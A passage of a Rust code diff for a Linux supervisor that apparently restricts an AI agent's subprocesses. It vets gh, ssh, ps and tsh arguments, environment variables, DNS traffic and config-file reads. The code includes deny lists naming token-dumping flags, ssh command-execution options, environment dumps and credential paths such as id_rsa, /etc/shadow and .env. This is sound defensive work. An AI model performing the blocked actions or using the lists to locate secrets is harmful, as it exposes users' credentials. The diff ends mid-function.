@@ -16,6 +16,8 @@ pub struct SuperviseOptions<'a> {
     pub session_id: Option<&'a str>,
     pub extra_allow_hosts: &'a [String],
     pub path_grants: &'a [crate::grants::PathGrant],
+    pub session_grants: &'a [crate::state::ApprovedGrant],
+    pub untainted_session: bool,
     pub allow_gpg_signing: bool,
     pub allow_all_net: bool,
     pub audit_only: bool,
@@ -197,6 +199,263 @@ fn is_ssh_agent_socket_reason(why: &str) -> bool {
     )
 }
 
+fn is_user_dbus_session_socket(path: &str, euid: u32) -> bool {
+    if path.starts_with('@') {
+        return false;
+    }
+    let trimmed = path.trim();
+    if trimmed.is_empty() || trimmed.contains("..") {
+        return false;
+    }
+    let expected_run = format!("/run/user/{euid}/bus");
+    let expected_var_run = format!("/var/run/user/{euid}/bus");
+    trimmed == expected_run || trimmed == expected_var_run
+}
+
+fn is_trusted_system_ca_env_path(val: &str) -> bool {
+    if val.is_empty() || val.contains("..") {
+        return false;
+    }
+    [
+        "/etc/ssl/",
+        "/etc/pki/",
+        "/usr/share/ca-certificates/",
+        "/usr/share/pki/",
+        "/var/lib/ca-certificates/",
+        "/nix/store/",
+    ]
+    .iter()
+    .any(|pfx| val.starts_with(pfx))
+}
+
+fn gh_keyring_env_allowed(
+    environ: &[u8],
+    expected_proxy_url: Option<&str>,
+    untainted: bool,
+) -> bool {
+    if !trusted_cli_env_allowed(environ) {
+        return false;
+    }
+    for kv in environ.split(|&b| b == 0) {
+        if kv.is_empty() {
+            continue;
+        }
+        let (raw_k, raw_v) = match kv.iter().position(|&b| b == b'=') {
+            Some(eq) => (&kv[..eq], &kv[eq + 1..]),
+            None => (kv, &[][..]),
+        };
+        let key = String::from_utf8_lossy(raw_k).to_ascii_uppercase();
+        let val = String::from_utf8_lossy(raw_v);
+        match key.as_str() {
+            "GH_CONFIG_DIR" | "GLAB_CONFIG_DIR" | "GH_BROWSER" | "GODEBUG" => return false,
+            "GH_PAGER" => {
+                let trimmed = val.trim();
+                if !trimmed.is_empty() && trimmed != "cat" && trimmed != "/bin/cat" && trimmed != "/usr/bin/cat" {
+                    return false;
+                }
+            }
+            "GH_FORCE_TTY" => {
+                let trimmed = val.trim().to_ascii_lowercase();
+                if !trimmed.is_empty() && !matches!(trimmed.as_str(), "0" | "false" | "no") {
+                    return false;
+                }
+            }
+            "SSL_CERT_FILE" | "SSL_CERT_DIR" => {
+                if !val.is_empty() && !is_trusted_system_ca_env_path(&val) {
+                    return false;
+                }
+            }
+            "GH_HOST" | "GITLAB_HOST" | "GH_ENTERPRISE_TOKEN" | "GITHUB_ENTERPRISE_TOKEN"
+                if !untainted =>
+            {
+                return false;
+            }
+            "HTTP_PROXY" | "HTTPS_PROXY" | "ALL_PROXY" if !untainted => {
+                if !val.is_empty() && Some(val.as_ref()) != expected_proxy_url {
+                    return false;
+                }
+            }
+            _ => {}
+        }
+    }
+    true
+}
+
+fn is_github_default_host(h: &str) -> bool {
+    let clean = h.trim().trim_end_matches('.').to_ascii_lowercase();
+    matches!(clean.as_str(), "github.com" | "api.github.com")
+}
+
+fn gh_keyring_argv_allowed(
+    trusted_cli: Option<&str>,
+    argv: &[String],
+    untainted: bool,
+    policy: &Policy,
+) -> bool {
+    if !matches!(trusted_cli, Some("gh" | "glab")) || argv.len() < 2 {
+        return false;
+    }
+    for a in &argv[1..] {
+        let lower = a.to_ascii_lowercase();
+        if lower == "--show-token"
+            || lower.starts_with("--show-token=")
+            || lower == "-w"
+            || lower == "--web"
+            || lower.starts_with("--web=")
+        {
+            return false;
+        }
+    }
+
+    let check_host_arg = |h: &str| -> bool {
+        untainted || is_github_default_host(h) || crate::policy::host_is_allowed(h.trim(), policy)
+    };
+
+    let mut i = 1usize;
+    while i < argv.len() {
+        let a = argv[i].as_str();
+        if a == "--" {
+            return false;
+        }
+        if matches!(a, "--version" | "-v" | "--help") && i + 1 == argv.len() {
+            return true;
+        }
+        if matches!(a, "-R" | "--repo") {
+            i += 2;
+            continue;
+        }
+        if a.starts_with("-R") || a.starts_with("--repo=") {
+            i += 1;
+            continue;
+        }
+        if a == "--hostname" {
+            let Some(h) = argv.get(i + 1) else {
+                return false;
+            };
+            if !check_host_arg(h) {
+                return false;
+            }
+            i += 2;
+            continue;
+        }
+        if let Some(h) = a.strip_prefix("--hostname=") {
+            if !check_host_arg(h) {
+                return false;
+            }
+            i += 1;
+            continue;
+        }
+        if a.starts_with('-') {
+            return false;
+        }
+        break;
+    }
+
+    let Some(sub) = argv.get(i).map(|s| s.to_ascii_lowercase()) else {
+        return false;
+    };
+    if sub == "version" || sub == "help" {
+        return true;
+    }
+    if matches!(
+        sub.as_str(),
+        "extension"
+            | "extensions"
+            | "ext"
+            | "alias"
+            | "config"
+            | "browse"
+            | "codespace"
+            | "cs"
+            | "ssh-key"
+            | "gpg-key"
+            | "secret"
+    ) {
+        return false;
+    }
+
+    // Check any trailing `--hostname` flags after the subcommand as well.
+    let mut k = i + 1;
+    while k < argv.len() {
+        let tok = argv[k].as_str();
+        if tok == "--hostname" || (sub == "auth" && tok == "-h") {
+            let Some(h) = argv.get(k + 1) else {
+                return false;
+            };
+            if !check_host_arg(h) {
+                return false;
+            }
+            k += 2;
+            continue;
+        }
+        if let Some(h) = tok.strip_prefix("--hostname=") {
+            if !check_host_arg(h) {
+                return false;
+            }
+        }
+        k += 1;
+    }
+
+    if sub == "auth" {
+        let mut saw_status = false;
+        let mut j = i + 1;
+        while j < argv.len() {
+            let tok = argv[j].as_str();
+            let lower = tok.to_ascii_lowercase();
+            if tok.starts_with('-') && !tok.starts_with("--") && tok[1..].contains('t') {
+                return false;
+            }
+            if matches!(lower.as_str(), "-h" | "--hostname") {
+                j += 2;
+                continue;
+            }
+            if lower.starts_with("--hostname=") {
+                j += 1;
+                continue;
+            }
+            if tok.starts_with('-') {
+                j += 1;
+                continue;
+            }
+            if !saw_status {
+                if lower != "status" {
+                    return false;
+                }
+                saw_status = true;
+            } else {
+                return false;
+            }
+            j += 1;
+        }
+        return saw_status;
+    }
+
+    // PreToolUse (or user confirmation) already governs which `gh` mutations may execute;
+    // once allowed to run, `gh` must be able to read its keyring token so approved PR reviews,
+    // comments, GraphQL queries, and API calls never fail with HTTP 401.
+    matches!(
+        sub.as_str(),
+        "pr" | "mr"
+            | "issue"
+            | "run"
+            | "ci"
+            | "workflow"
+            | "release"
+            | "repo"
+            | "api"
+            | "search"
+            | "status"
+            | "gist"
+            | "label"
+            | "project"
+            | "ruleset"
+            | "variable"
+            | "cache"
+            | "attestation"
+            | "org"
+    )
+}
+
 fn docker_readonly_argv_allowed(argv: &[String], untainted: bool) -> bool {
     if argv.len() < 2 {
         return false;
@@ -263,13 +522,143 @@ fn docker_readonly_argv_allowed(argv: &[String], untainted: bool) -> bool {
     }
 }
 
-fn ssh_client_argv_safe(argv: &[String]) -> bool {
-    let lower_joined = argv.iter().skip(1).map(|s| s.to_ascii_lowercase()).collect::<Vec<_>>();
-    !lower_joined.iter().any(|a| {
-        a.contains("proxycommand")
-            || a.contains("localcommand")
-            || a.contains("knownhostscommand")
-    })
+fn ssh_option_str_forbidden(lower: &str, untainted: bool) -> bool {
+    if lower.contains("proxycommand")
+        || lower.contains("localcommand")
+        || lower.contains("knownhostscommand")
+    {
+        return true;
+    }
+    !untainted
+        && (lower.contains("forwardagent")
+            || lower.contains("pkcs11provider")
+            || lower.contains("securitykeyprovider")
+            || lower.contains("remoteforward")
+            || lower.contains("dynamicforward"))
+}
+
+fn ssh_client_argv_safe(argv: &[String], untainted: bool) -> bool {
+    const SSH_OPTS_WITH_ARG: &[char] = &[
+        'B', 'b', 'c', 'D', 'E', 'e', 'F', 'I', 'i', 'J', 'L', 'l', 'm', 'O', 'o', 'P', 'p', 'Q',
+        'R', 'S', 'W', 'w',
+    ];
+    let mut i = 1usize;
+    while i < argv.len() {
+        let a = argv[i].as_str();
+        if a == "--" {
+            break;
+        }
+        let lower = a.to_ascii_lowercase();
+        if ssh_option_str_forbidden(&lower, untainted) {
+            return false;
+        }
+        if let Some(shorts) = a.strip_prefix('-').filter(|s| !s.starts_with('-')) {
+            let mut skip_next_for: Option<char> = None;
+            for (ci, ch) in shorts.char_indices() {
+                // Custom config file `-F` could hide `ProxyCommand` or `ForwardAgent`.
+                if ch == 'F' {
+                    return false;
+                }
+                if !untainted && matches!(ch, 'A' | 'I' | 'R' | 'D' | 'w') {
+                    return false;
+                }
+                if SSH_OPTS_WITH_ARG.contains(&ch) {
+                    if ci + ch.len_utf8() == shorts.len() {
+                        skip_next_for = Some(ch);
+                    }
+                    break;
+                }
+            }
+            if let Some(opt_ch) = skip_next_for {
+                if opt_ch == 'o'
+                    && let Some(opt_val) = argv.get(i + 1)
+                    && ssh_option_str_forbidden(&opt_val.to_ascii_lowercase(), untainted)
+                {
+                    return false;
+                }
+                i += 2;
+                continue;
+            }
+        }
+        i += 1;
+    }
+    true
+}
+
+fn ps_argv_safe_no_environ_dump(argv: &[String]) -> bool {
+    let mut i = 1usize;
+    while i < argv.len() {
+        let a = argv[i].as_str();
+        let lower = a.to_ascii_lowercase();
+        if matches!(lower.as_str(), "-o" | "-f" | "--format" | "o")
+            && let Some(fmt) = argv.get(i + 1)
+        {
+            let fl = fmt.to_ascii_lowercase();
+            if fl
+                .split([',', ' '])
+                .any(|col| matches!(col.trim(), "env" | "environ" | "environment"))
+            {
+                return false;
+            }
+        }
+        if let Some(fmt) = lower
+            .strip_prefix("--format=")
+            .or_else(|| lower.strip_prefix("-o"))
+            && !fmt.is_empty()
+            && fmt
+                .split([',', ' '])
+                .any(|col| matches!(col.trim(), "env" | "environ" | "environment"))
+        {
+            return false;
+        }
+        if lower == "-e" {
+            // POSIX `-e` means "select all processes" (safe); BSD `e` (without `-`, e.g. `ps e` or `ps auxe`)
+            // appends process environment variables to command output.
+            i += 1;
+            continue;
+        }
+        if !a.starts_with('-')
+            && a.bytes().all(|b| b.is_ascii_alphabetic())
+            && a.contains('e')
+        {
+            return false;
+        }
+        i += 1;
+    }
+    true
+}
+
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+fn tsh_argv_safe_kube_or_readonly(argv: &[String]) -> bool {
+    let mut pos = Vec::new();
+    let mut skip_next = false;
+    for a in argv.iter().skip(1) {
+        if skip_next {
+            skip_next = false;
+            continue;
+        }
+        if matches!(
+            a.as_str(),
+            "--proxy" | "-p" | "--user" | "--cluster" | "-c" | "--format" | "-f" | "--auth"
+        ) {
+            skip_next = true;
+            continue;
+        }
+        if a.starts_with('-') {
+            continue;
+        }
+        pos.push(a.to_ascii_lowercase());
+        if pos.len() >= 2 {
+            break;
+        }
+    }
+    match pos.as_slice() {
+        [c1, c2, ..] if c1 == "kube" && matches!(c2.as_str(), "credentials" | "ls" | "sessions") => {
+            true
+        }
+        [c1, ..] if matches!(c1.as_str(), "status" | "clusters" | "ls" | "version") => true,
+        _ => false,
+    }
 }
 
 fn trusted_cli_env_allowed(environ: &[u8]) -> bool {
@@ -316,7 +705,7 @@ mod linux {
     use crate::audit::record_block;
     use crate::ebpf::{EgressAllowlist, is_disallowed_resolved_hostname_ip, parse_resolv_conf};
     use crate::policy::{
-        evaluate_runtime_exec_argv, host_is_allowed, matches_credential_path,
+        evaluate_runtime_exec_argv_for_session, host_is_allowed, matches_credential_path,
         matches_persistence_write_path_with_cwd,
     };
     use crate::proxy::{self, LocalEgressProxy};
@@ -1063,12 +1452,12 @@ mod linux {
                     };
                     let pkt = buf[..n].to_vec();
                     let upstream = ctx.resolve_dns_upstream(peer, is_v6);
-                    if ctx.check_dns_packet(upstream, &pkt, "UDP").is_err() {
+                    let Ok(learn_ips) = ctx.check_dns_packet(upstream, &pkt, "UDP") else {
                         if let Some(refused) = build_dns_refused_reply(&pkt) {
                             let _ = sock.send_to(&refused, peer);
                         }
                         continue;
-                    }
+                    };
                     if in_flight.load(Ordering::Acquire) >= 64 {
                         if let Some(refused) = build_dns_refused_reply(&pkt) {
                             let _ = sock.send_to(&refused, peer);
@@ -1100,7 +1489,9 @@ mod linux {
                             if up.send_to(&pkt, norm_upstream).is_ok() {
                                 let mut rbuf = [0u8; 4096];
                                 if let Ok((rn, _)) = up.recv_from(&mut rbuf) {
-                                    ctx_w.learn_dns_response_ips(&rbuf[..rn]);
+                                    if learn_ips {
+                                        ctx_w.learn_dns_response_ips(&rbuf[..rn]);
+                                    }
                                     let _ = reply_sock.send_to(&rbuf[..rn], peer);
                                 }
                             }
@@ -1158,14 +1549,14 @@ mod linux {
                                 break;
                             }
                             let upstream = ctx_w.resolve_dns_upstream(peer, is_v6);
-                            if ctx_w.check_dns_packet(upstream, &pkt, "TCP").is_err() {
+                            let Ok(learn_ips) = ctx_w.check_dns_packet(upstream, &pkt, "TCP") else {
                                 if let Some(refused) = build_dns_refused_reply(&pkt) {
                                     let rlen = (refused.len() as u16).to_be_bytes();
                                     let _ = stream.write_all(&rlen);
                                     let _ = stream.write_all(&refused);
                                 }
                                 continue;
-                            }
+                            };
                             let norm_upstream = match upstream.ip() {
                                 IpAddr::V6(v6) => v6
                                     .to_ipv4_mapped()
@@ -1195,7 +1586,9 @@ mod linux {
                             if up.read_exact(&mut rbuf).is_err() {
                                 break;
                             }
-                            ctx_w.learn_dns_response_ips(&rbuf);
+                            if learn_ips {
+                                ctx_w.learn_dns_response_ips(&rbuf);
+                            }
                             if stream.write_all(&rlen_buf).is_err()
                                 || stream.write_all(&rbuf).is_err()
                             {
@@ -1245,6 +1638,14 @@ mod linux {
         };
         let fd = unsafe { libc::open(cpath.as_ptr(), libc::O_RDONLY | libc::O_CLOEXEC) };
         if fd < 0 {
+            let err = std::io::Error::last_os_error()
+                .raw_os_error()
+                .unwrap_or(libc::ESRCH);
+            if matches!(err, libc::EACCES | libc::EPERM)
+                && Path::new(&format!("/proc/{pid}")).exists()
+            {
+                return Err(libc::EACCES);
+            }
             return Err(libc::ESRCH);
         }
         let r = unsafe {
@@ -1311,7 +1712,11 @@ mod linux {
         path.to_path_buf()
     }
 
-    fn resolve_child_path(pid: u32, dirfd: i32, raw_path: &str) -> (PathBuf, String) {
+    fn resolve_child_path_with_lexical(
+        pid: u32,
+        dirfd: i32,
+        raw_path: &str,
+    ) -> (PathBuf, PathBuf, String) {
         let child_cwd = fs::read_link(format!("/proc/{pid}/cwd"))
             .unwrap_or_else(|_| PathBuf::from("/"));
         let cwd_str = child_cwd.to_string_lossy().into_owned();
@@ -1321,10 +1726,10 @@ mod linux {
             } else {
                 fs::read_link(format!("/proc/{pid}/fd/{dirfd}")).unwrap_or(child_cwd)
             };
-            return (canonicalize_existing_prefix(&base), cwd_str);
+            return (canonicalize_existing_prefix(&base), base, cwd_str);
         }
         let p = Path::new(raw_path);
-        let joined = if p.is_absolute() {
+        let joined_raw = if p.is_absolute() {
             p.to_path_buf()
         } else if dirfd == libc::AT_FDCWD {
             child_cwd.join(p)
@@ -1332,7 +1737,23 @@ mod linux {
             let base = fs::read_link(format!("/proc/{pid}/fd/{dirfd}")).unwrap_or(child_cwd);
             base.join(p)
         };
-        (canonicalize_existing_prefix(&joined), cwd_str)
+        let joined_str = joined_raw.to_string_lossy();
+        let joined = if joined_str == "/proc/self" || joined_str == "/proc/thread-self" {
+            PathBuf::from(format!("/proc/{pid}"))
+        } else if let Some(rest) = joined_str
+            .strip_prefix("/proc/self/")
+            .or_else(|| joined_str.strip_prefix("/proc/thread-self/"))
+        {
+            PathBuf::from(format!("/proc/{pid}/{rest}"))
+        } else {
+            joined_raw
+        };
+        (canonicalize_existing_prefix(&joined), joined, cwd_str)
+    }
+
+    fn resolve_child_path(pid: u32, dirfd: i32, raw_path: &str) -> (PathBuf, String) {
+        let (canon, _, cwd_str) = resolve_child_path_with_lexical(pid, dirfd, raw_path);
+        (canon, cwd_str)
     }
 
     const TRUSTED_SYSTEM_EXE_DIRS: &[&str] = &[
@@ -1349,8 +1770,9 @@ mod linux {
     ];
 
     const TRUSTED_CLI_EXE_NAMES: &[&str] = &[
-        "ssh", "scp", "sftp", "gh", "glab", "kubectl", "helm", "aws", "gcloud", "az", "vault",
-        "docker", "podman", "ps", "pgrep", "pkill", "pidof", "htop", "top",
+        "ssh", "scp", "sftp", "gh", "glab", "kubectl", "helm", "tsh", "bws", "bw", "aws",
+        "gcloud", "az", "vault", "docker", "podman", "ps", "pgrep", "pkill", "pidof", "htop",
+        "top",
     ];
 
     fn is_untrusted_exe_path(path: &Path, workspace_cwd: Option<&Path>) -> bool {
@@ -1372,6 +1794,115 @@ mod linux {
             && path.starts_with(ws)
         {
             return true;
+        }
+        false
+    }
+
+    const TRUSTED_SYSTEM_BROWSER_EXE_PREFIXES: &[&str] = &[
+        "/usr/lib/chromium",
+        "/usr/lib64/chromium",
+        "/usr/libexec/chromium",
+        "/usr/bin/chromium",
+        "/opt/google/chrome",
+        "/usr/lib/google-chrome",
+        "/usr/lib64/google-chrome",
+        "/usr/bin/google-chrome",
+        "/usr/lib/firefox",
+        "/usr/lib64/firefox",
+        "/usr/bin/firefox",
+        "/opt/firefox",
+        "/usr/lib/webkit",
+        "/usr/lib64/webkit",
+        "/usr/libexec/webkit",
+        "/usr/bin/bwrap",
+    ];
+
+    fn is_browser_or_sandbox_comm(comm: &str) -> bool {
+        let c = comm.trim();
+        matches!(
+            c,
+            "chromium"
+                | "chromium-browse"
+                | "chrome"
+                | "google-chrome"
+                | "chrome_crashpad"
+                | "crashpad_handle"
+                | "nacl_helper"
+                | "firefox"
+                | "firefox-bin"
+                | "Web Content"
+                | "Isolated Web Co"
+                | "Socket Process"
+                | "Utility Process"
+                | "RDD Process"
+                | "ForkServer"
+                | "bwrap"
+        ) || c.starts_with("WebKit")
+            || c.starts_with("webkit")
+    }
+
+    fn read_proc_ppid_and_uid(pid: u32) -> Option<(u32, u32)> {
+        let status = fs::read_to_string(format!("/proc/{pid}/status")).ok()?;
+        let mut ppid: Option<u32> = None;
+        let mut ruid: Option<u32> = None;
+        for line in status.lines() {
+            if let Some(rest) = line.strip_prefix("PPid:") {
+                ppid = rest.trim().parse::<u32>().ok();
+            } else if let Some(rest) = line.strip_prefix("Uid:") {
+                ruid = rest
+                    .split_whitespace()
+                    .next()
+                    .and_then(|s| s.parse::<u32>().ok());
+            }
+            if let (Some(p), Some(u)) = (ppid, ruid) {
+                return Some((p, u));
+            }
+        }
+        None
+    }
+
+    /// Returns true when `pid` is a `PR_SET_DUMPABLE=0` / `CLONE_NEWUSER` helper (such as
+    /// Chromium's `chrome_crashpad_handler` or zygote/renderer sandbox) spawned by a root-owned
+    /// system browser binary. Note that any non-setuid `execve` resets `mm->dumpable = 1` in the
+    /// Linux kernel (`begin_new_exec`), so an exec'd child binary becomes readable via `/proc/pid/mem`
+    /// again and undergoes normal path inspection.
+    fn is_verified_system_browser_sandbox_helper(pid: u32) -> bool {
+        let Ok(comm) = fs::read_to_string(format!("/proc/{pid}/comm")) else {
+            return false;
+        };
+        if !is_browser_or_sandbox_comm(&comm) {
+            return false;
+        }
+        let my_euid = unsafe { libc::geteuid() };
+        let mut cur = pid;
+        for _ in 0..8 {
+            if cur <= 1 {
+                break;
+            }
+            if let Ok(canon) = fs::canonicalize(format!("/proc/{cur}/exe"))
+                && let Ok(meta) = fs::metadata(&canon)
+                && meta.is_file()
+                && meta.uid() == 0
+                && (meta.mode() & 0o022) == 0
+            {
+                let s = canon.to_string_lossy();
+                if TRUSTED_SYSTEM_BROWSER_EXE_PREFIXES
+                    .iter()
+                    .any(|pfx| s.starts_with(pfx))
+                {
+                    return true;
+                }
+            }
+            let Some((ppid, ruid)) = read_proc_ppid_and_uid(cur) else {
+                break;
+            };
+            if ruid != my_euid && ruid != 0 {
+                break;
+            }
+            if ppid <= 1 || ppid == cur {
+                break;
+            }
+            cur = ppid;
         }
         false
     }
@@ -1467,6 +1998,28 @@ mod linux {
                     }
                 }
             }
+            // Teleport Connect / auto-versioned `tsh` re-execs cluster-matched binaries under `~/.tsh/bin/<ver>/tsh`.
+            if let Some(home) = std::env::var_os("HOME") {
+                let tsh_bin_root = PathBuf::from(home).join(".tsh/bin");
+                let mut tsh_cands = vec![tsh_bin_root.join("tsh")];
+                if let Ok(entries) = fs::read_dir(&tsh_bin_root) {
+                    for ent in entries.flatten().take(32) {
+                        tsh_cands.push(ent.path().join("tsh"));
+                    }
+                }
+                for cand in tsh_cands {
+                    if let Ok(canon) = fs::canonicalize(&cand)
+                        && !is_untrusted_exe_path(&canon, workspace_cwd.as_deref())
+                        && let Ok(meta) = fs::metadata(&canon)
+                        && meta.is_file()
+                        && (meta.mode() & 0o111) != 0
+                        && (meta.mode() & 0o002) == 0
+                        && (meta.uid() == 0 || meta.uid() == my_euid)
+                    {
+                        path_cli_exes.insert(("tsh".to_string(), meta.dev(), meta.ino()));
+                    }
+                }
+            }
 
             Self {
                 guard_exes,
@@ -1559,19 +2112,88 @@ mod linux {
         }
     }
 
+    fn is_safe_symlinked_own_config_target(canon_path: &str) -> bool {
+        if canon_path.is_empty()
+            || canon_path.starts_with("/proc/")
+            || canon_path.starts_with("/dev/")
+            || canon_path.starts_with("/sys/")
+            || canon_path.starts_with("/tmp/")
+            || canon_path.starts_with("/var/tmp/")
+        {
+            return false;
+        }
+        let p = Path::new(canon_path);
+        let Ok(meta) = fs::metadata(p) else {
+            return false;
+        };
+        if !meta.is_file() {
+            return false;
+        }
+        let my_euid = unsafe { libc::geteuid() };
+        if (meta.mode() & 0o002) != 0 || (meta.uid() != my_euid && meta.uid() != 0) {
+            return false;
+        }
+        let lower = canon_path.to_ascii_lowercase();
+        let fname = p
+            .file_name()
+            .and_then(|s| s.to_str())
+            .unwrap_or("")
+            .to_ascii_lowercase();
+        !(lower.contains("id_rsa")
+            || lower.contains("id_ed25519")
+            || lower.contains("id_ecdsa")
+            || lower.contains("id_dsa")
+            || lower.contains("id_mldsa")
+            || lower.contains("authorized_keys")
+            || lower.contains("private-keys")
+            || lower.contains("secring")
+            || lower.contains("openpgp-revocs")
+            || lower.contains("/etc/shadow")
+            || lower.contains("device.key")
+            || lower.contains("token.cred")
+            || lower.contains("sync.env")
+            || lower.contains(".credentials.json")
+            || lower.contains("oauth_creds.json")
+            || fname == ".env"
+            || fname.starts_with(".env.")
+            || fname.ends_with(".key")
+            || fname.ends_with(".pem")
+            || fname.ends_with(".p12")
+            || fname.ends_with(".pfx")
+            || fname.ends_with(".cred"))
+    }
+
+    fn is_ssh_known_hosts_or_control_mux_path(lower: &str) -> bool {
+        let Some((_, after_ssh)) = lower.rsplit_once("/.ssh/") else {
+            return false;
+        };
+        if after_ssh.is_empty() || after_ssh.contains('/') || after_ssh.contains("..") {
+            return false;
+        }
+        after_ssh == "known_hosts"
+            || after_ssh == "known_hosts2"
+            || after_ssh.starts_with("known_hosts.")
+            || after_ssh.starts_with("s.")
+            || after_ssh.starts_with("cm-")
+            || after_ssh.starts_with("master-")
+            || after_ssh.starts_with("control-")
+            || after_ssh.starts_with("mux-")
+    }
+
     fn client_allowed_own_config(
         exe_base: Option<&str>,
         resolved_str: &str,
         write_intent: bool,
         untainted_clean_proc: bool,
     ) -> bool {
-        if write_intent {
-            return false;
-        }
         let Some(exe) = exe_base else {
             return false;
         };
         let lower = resolved_str.to_ascii_lowercase();
+        if write_intent {
+            return matches!(exe, "ssh" | "scp" | "sftp")
+                && is_ssh_known_hosts_or_control_mux_path(&lower);
+        }
         match exe {
             "ssh" | "scp" | "sftp" => {
                 if untainted_clean_proc {
@@ -1579,16 +2201,35 @@ mod linux {
                 } else {
                     (lower.ends_with("/.ssh/config")
                         || lower.contains("/.ssh/config.d/")
-                        || lower.ends_with("/.ssh/known_hosts")
-                        || lower.ends_with("/.ssh/known_hosts2"))
-                        && !lower.contains("id_rsa")
-                        && !lower.contains("id_ed25519")
-                        && !lower.contains("id_ecdsa")
+                        || is_ssh_known_hosts_or_control_mux_path(&lower)
+                        || (lower.contains("/.ssh/") && lower.ends_with(".pub")))
+                        && !lower.ends_with("authorized_keys")
                 }
             }
-            "gh" => lower.contains("/.config/gh/"),
-            "glab" => lower.contains("/.config/glab-cli/"),
-            "kubectl" | "helm" => lower.contains("/.kube/config") || lower.ends_with("kubeconfig"),
+            "gh" => {
+                lower.contains("/.config/gh/")
+                    || lower.ends_with("/.ssh/known_hosts")
+                    || lower.ends_with("/.ssh/known_hosts2")
+            }
+            "git" => {
+                lower.ends_with("/.ssh/known_hosts") || lower.ends_with("/.ssh/known_hosts2")
+            }
+            "glab" => {
+                lower.contains("/.config/glab-cli/")
+                    || lower.ends_with("/.ssh/known_hosts")
+                    || lower.ends_with("/.ssh/known_hosts2")
+            }
+            "kubectl" | "helm" => {
+                lower.contains("/.kube/")
+                    || lower.ends_with("kubeconfig")
+                    || lower.contains("/.config/helm/")
+                    || lower.contains("/.cache/helm/")
+            }
+            "bws" | "bw" if untainted_clean_proc => {
+                lower.ends_with("/.bws.config")
+                    || lower.contains("/.config/bws/")
+                    || lower.contains("/.config/bitwarden")
+            }
             "aws" if untainted_clean_proc => lower.contains("/.aws/"),
             "gcloud" if untainted_clean_proc => lower.contains("/.config/gcloud/"),
             "az" if untainted_clean_proc => lower.contains("/.azure/"),
@@ -1601,8 +2242,39 @@ mod linux {
                     || lower.contains("/.config/agent-gate/")
                     || lower.contains("/.cache/agent-taint/")
             }
+            _ if untainted_clean_proc => {
+                (lower.ends_with("/.ssh/config")
+                    || lower.contains("/.ssh/config.d/")
+                    || lower.ends_with("/.ssh/known_hosts")
+                    || lower.ends_with("/.ssh/known_hosts2"))
+                    && !lower.contains("id_rsa")
+                    && !lower.contains("id_ed25519")
+                    && !lower.contains("id_ecdsa")
+                    && !lower.contains("id_dsa")
+                    && !lower.ends_with("authorized_keys")
+            }
             _ => false,
         }
+    }
+
+    pub(super) fn client_allowed_own_config_or_symlink(
+        exe_base: Option<&str>,
+        canon_str: &str,
+        lex_joined_str: &str,
+        write_intent: bool,
+        untainted_clean_proc: bool,
+    ) -> bool {
+        if client_allowed_own_config(exe_base, canon_str, write_intent, untainted_clean_proc) {
+            return true;
+        }
+        !write_intent
+            && client_allowed_own_config(
+                exe_base,
+                lex_joined_str,
+                write_intent,
+                untainted_clean_proc,
+            )
+            && is_safe_symlinked_own_config_target(canon_str)
     }
 
     pub(super) fn parse_unix_sockaddr(raw: &[u8]) -> Option<String> {
@@ -1804,8 +2476,11 @@ mod linux {
         ssh_auth_socks: Vec<String>,
         net: Mutex<NetState>,
         path_grants: Vec<crate::grants::PathGrant>,
+        session_grants: Vec<crate::state::ApprovedGrant>,
+        untainted_session: bool,
         allow_gpg_signing: bool,
         hinted: Mutex<HashSet<String>>,
+        clean_secret_opens: Mutex<HashSet<String>>,
     }
 
     impl SupervisorCtx {
@@ -1846,9 +2521,24 @@ mod linux {
                     logged_blocks: HashSet::new(),
                 }),
                 path_grants: Vec::new(),
+                session_grants: Vec::new(),
+                untainted_session: false,
                 allow_gpg_signing: false,
                 hinted: Mutex::new(HashSet::new()),
+                clean_secret_opens: Mutex::new(HashSet::new()),
             })
+        }
+
+        fn is_clean_integrity_only_mode(&self) -> bool {
+            self.untainted_session && !self.policy.effective_mode().is_stateless_lockdown()
+        }
+
+        fn is_guard_or_system_secret_path(lower: &str) -> bool {
+            lower.contains("agent-taint/")
+                || lower.contains("taintd-cloud/.env")
+                || lower == "/etc/shadow"
+                || lower == "/etc/gshadow"
+                || lower == "/etc/master.passwd"
         }
 
         fn child_has_unmodified_loader_and_maps(&self, pid: u32) -> bool {
@@ -1872,6 +2562,143 @@ mod linux {
             )
         }
 
+        fn read_proc_ppid(pid: u32) -> Option<u32> {
+            let status = fs::read_to_string(format!("/proc/{pid}/status")).ok()?;
+            for line in status.lines() {
+                if let Some(rest) = line.strip_prefix("PPid:") {
+                    return rest.trim().parse::<u32>().ok().filter(|&p| p > 1);
+                }
+            }
+            None
+        }
+
+        fn clean_proc_env_safe(pid: u32) -> bool {
+            let Ok(env) = fs::read(format!("/proc/{pid}/environ")) else {
+                return false;
+            };
+            trusted_cli_env_allowed(&env)
+                && env.split(|&b| b == 0).all(|kv| {
+                    let key = kv.split(|&b| b == b'=').next().unwrap_or(kv);
+                    let key = String::from_utf8_lossy(key).to_ascii_uppercase();
+                    !matches!(key.as_str(), "PYTHONINSPECT" | "PYTHONSTARTUP")
+                })
+        }
+
+        fn argv_is_opaque_devops_runner(argv: &[String]) -> bool {
+            let Some(first) = argv.first() else {
+                return false;
+            };
+            let base0 = std::path::Path::new(first)
+                .file_name()
+                .and_then(|s| s.to_str())
+                .unwrap_or(first.as_str());
+
+            let resolve_python_script = |target_name: &str| -> Option<&[String]> {
+                if base0 == target_name {
+                    return Some(&argv[1..]);
+                }
+                if base0.starts_with("python") {
+                    let mut i = 1usize;
+                    while i < argv.len() {
+                        let a = argv[i].as_str();
+                        if matches!(a, "-c" | "-m") {
+                            return None;
+                        }
+                        if a == "--" {
+                            break;
+                        }
+                        if !a.starts_with('-') {
+                            let sb = std::path::Path::new(a)
+                                .file_name()
+                                .and_then(|s| s.to_str())
+                                .unwrap_or(a);
+                            if sb == target_name {
+                                return Some(&argv[i + 1..]);
+                            }
+                            break;
+                        }
+                        i += 1;
+                    }
+                }
+                None
+            };
+
+            if let Some(tail) = resolve_python_script("ansible-playbook") {
+                let mut v_count = 0usize;
+                for arg in tail {
+                    let a = arg.as_str();
+                    if a == "--verbose" {
+                        v_count += 1;
+                    } else if let Some(rest) = a.strip_prefix('-')
+                        && !rest.is_empty()
+                        && rest.bytes().all(|b| b == b'v')
+                    {
+                        v_count += rest.len();
+                    }
+                }
+                return v_count < 3;
+            }
+
+            if let Some(tail) = resolve_python_script("ansible-vault") {
+                let subcmd = tail.iter().find(|a| !a.starts_with('-')).map(String::as_str);
